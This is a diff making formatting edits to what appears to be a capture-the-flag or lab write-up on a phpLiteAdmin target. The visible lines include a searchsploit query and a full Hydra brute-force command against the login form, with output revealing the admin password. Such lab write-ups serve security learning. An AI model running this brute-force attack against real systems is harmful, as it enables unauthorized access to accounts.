@@ -111,9 +111,11 @@ I performed another Gobuster scan against HTTPS.
 I investigated the database interface and identified it as phpLiteAdmin.
 
 I also searched for known phpLiteAdmin vulnerabilities:
-![](images/11.png)
-
 ![](images/10.png)
+
+
+
+![](images/11.png)
 ``` bash
 ┌─[iamwhoiam@stp369]─[~]
 └──╼ $ searchsploit phpliteadmin
@@ -125,6 +127,7 @@ versions, including a remote PHP code execution vulnerability in version
 
 ### phpLiteAdmin Brute Force
 ![](images/12.png)
+```text
 ┌──(iamwhoiam㉿stp369)-[~]
 └─$ hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.129.80.19 https-post-form "/db/index.php:password=^PASS^&login=Log+In&proc_login=true:Incorrect" -t 64
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
@@ -136,8 +139,7 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-15 10:15:
 [443][http-post-form] host: 10.129.80.19   login: admin   password: password123
 1 of 1 target successfully completed, 1 valid password found
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-15 10:16:20
-┌──(iamwhoiam㉿stp369)-[~]
-└─$
+```
 
 ## 5. Exploiting File Inclusion
 
